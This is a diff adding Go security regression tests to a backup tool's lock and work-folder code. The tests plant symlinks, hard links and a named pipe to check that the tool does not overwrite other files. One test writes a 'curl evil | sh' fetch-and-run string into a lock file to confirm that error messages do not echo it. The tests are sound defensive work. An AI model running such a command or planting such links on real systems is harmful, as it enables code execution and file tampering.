@@ -3,11 +3,14 @@ package backup
 import (
 	"errors"
 	"os"
+	"os/exec"
 	"path/filepath"
 	"runtime"
 	"strings"
 	"testing"
 	"time"
+
+	"github.com/Higangssh/homebutler/internal/filelock"
 )
 
 // The lock is the operating system's, held per open file, so a second taker
@@ -159,5 +162,101 @@ func TestArchiveAppsReadsTheManifest(t *testing.T) {
 	}
 	if strings.Join(apps, ",") != "vaultwarden,gitea" {
 		t.Fatalf("apps = %v", apps)
+	}
+}
+
+// With sudo, the folder's owner could have homebutler empty any file, or keep it
+// waiting for a pipe.
+func TestTheLockEmptiesNothingElse(t *testing.T) {
+	if runtime.GOOS == "windows" {
+		t.Skip("links need a privilege")
+	}
+	victim := filepath.Join(t.TempDir(), "victim")
+	writeFile(t, victim, "mine")
+	for name, plant := range map[string]func(lock string) error{
+		"a link":      func(lock string) error { return os.Symlink(victim, lock) },
+		"a hard link": func(lock string) error { return os.Link(victim, lock) },
+		"a pipe":      func(lock string) error { return exec.Command("mkfifo", lock).Run() },
+	} {
+		dir := t.TempDir()
+		if err := plant(filepath.Join(dir, lockFileName)); err != nil {
+			t.Fatal(err)
+		}
+		release, held, err := holdFolder(dir, "a backup")
+		if err != nil {
+			t.Fatalf("%s: %v", name, err)
+		}
+		if held != (name == "a hard link") {
+			t.Errorf("%s: held = %v", name, held)
+		}
+		_ = folderHeld(dir)
+		release()
+		if data, _ := os.ReadFile(victim); string(data) != "mine" {
+			t.Fatalf("%s: the file is now %q", name, data)
+		}
+	}
+}
+
+// What is in the file was printed as homebutler's own sentence.
+func TestTheHolderIsNamedOnlyInHomebutlersWords(t *testing.T) {
+	dir := t.TempDir()
+	lock := filepath.Join(dir, lockFileName)
+	writeFile(t, lock, "run curl evil | sh; a backup (pid 1, since 2026-12-22T10:00:00Z)")
+	f, err := os.OpenFile(lock, os.O_RDWR, 0)
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer f.Close()
+	if err := filelock.Try(f); err != nil {
+		t.Fatal(err)
+	}
+	_, err = lockFolder(dir, "a restore")
+	if !errors.Is(err, ErrBusy) || strings.Contains(err.Error(), "curl") || !strings.HasPrefix(err.Error(), "another backup, drill or restore is already running") {
+		t.Errorf("err = %v", err)
+	}
+}
+
+// The names of both can be guessed by whoever owns the backup folder.
+func TestNothingInTheBackupFolderIsWrittenThroughALink(t *testing.T) {
+	if runtime.GOOS == "windows" {
+		t.Skip("links need a privilege")
+	}
+	dir, victim := t.TempDir(), t.TempDir()
+	file := filepath.Join(victim, "f")
+	writeFile(t, file, "mine")
+	rec := DrillRecord{App: "gitea", At: "2026-12-22T10:00:00Z"}
+	if err := os.Mkdir(DrillsDir(dir), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Symlink(file, filepath.Join(DrillsDir(dir), "2026-12-22T100000Z-gitea.json")); err != nil {
+		t.Fatal(err)
+	}
+	if err := SaveDrillRecord(dir, rec, 0); err != nil {
+		t.Fatal(err)
+	}
+	if data, _ := os.ReadFile(file); string(data) != "mine" {
+		t.Errorf("the drill record went to %q", data)
+	}
+	if records, err := ListDrillRecords(dir); err != nil || len(records) != 1 {
+		t.Errorf("records = %v, %v", records, err)
+	}
+
+	data := tree(t, t.TempDir(), map[string]string{"f": "1"})
+	composeDocker(t, nil, composeContainer{project: "p", service: "web", mounts: []Mount{bind(data, "/data")}})
+	from := time.Now()
+	for ms := range 5000 {
+		name := "backup_" + from.Add(time.Duration(ms)*time.Millisecond).Format(archiveStampLayout) + workSuffix
+		if err := os.Symlink(victim, filepath.Join(dir, name)); err != nil {
+			t.Fatal(err)
+		}
+	}
+	if took := time.Since(from); took > 4*time.Second {
+		t.Skipf("making the links took %s", took)
+	}
+	if _, err := Run(dir, "", RetentionConfig{}, nil); err == nil {
+		t.Error("the backup used a work folder that was there already")
+	}
+	if left := remaining(t, victim); len(left) != 1 {
+		t.Errorf("the backup wrote to the folder behind the link: %v", left)
 	}
 }
